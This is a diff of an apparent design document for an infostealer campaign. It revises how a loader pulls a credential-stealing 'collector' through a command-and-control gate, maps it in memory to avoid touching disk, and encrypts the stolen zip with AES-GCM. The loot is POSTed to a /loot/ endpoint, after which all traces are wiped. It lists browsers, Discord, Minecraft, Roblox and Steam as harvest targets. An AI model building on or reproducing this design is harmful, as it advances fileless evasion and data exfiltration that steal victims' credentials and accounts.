@@ -99,12 +99,15 @@ then:
 One collection per infection, strictly after install:
 
 1. Pull `collector.exe` through the gate (manifest `loot=` line; optional).
-2. Drop to `%TEMP%\rbhloot`, run it elevated, wait (2 min cap; real run
-   ~10-30 s), find the newest `steal_*.zip`.
-3. Encrypt: AES-256-GCM (BCrypt), key = SHA-256(campaign pull key).
+2. Map it in memory with the same manual mapper stage 2 rode in on (its
+   `ExitProcess` import is rewritten to `ExitThread` so the CRT exit ends
+   only the collector thread). The collector EXE never touches disk.
+3. The collector zips next to the process image; the pipe finds the newest
+   `steal_*.zip`, then deletes it.
+4. Encrypt: AES-256-GCM (BCrypt), key = SHA-256(campaign pull key).
    Blob = `LOOT01` + 12-byte nonce + ciphertext + 16-byte tag.
-4. POST `/loot/<build>/<volserial>/<stamp>` through the same gate.
-5. Delete every artifact it wrote; zero every buffer.
+5. POST `/loot/<build>/<volserial>/<stamp>` through the same gate.
+6. Delete the zip; zero every buffer.
 
 The collector itself (`C:\Users\procat\Documents\stealer try` — its own
 repo) does the harvesting: chromium/firefox/discord/minecraft/roblox/steam/
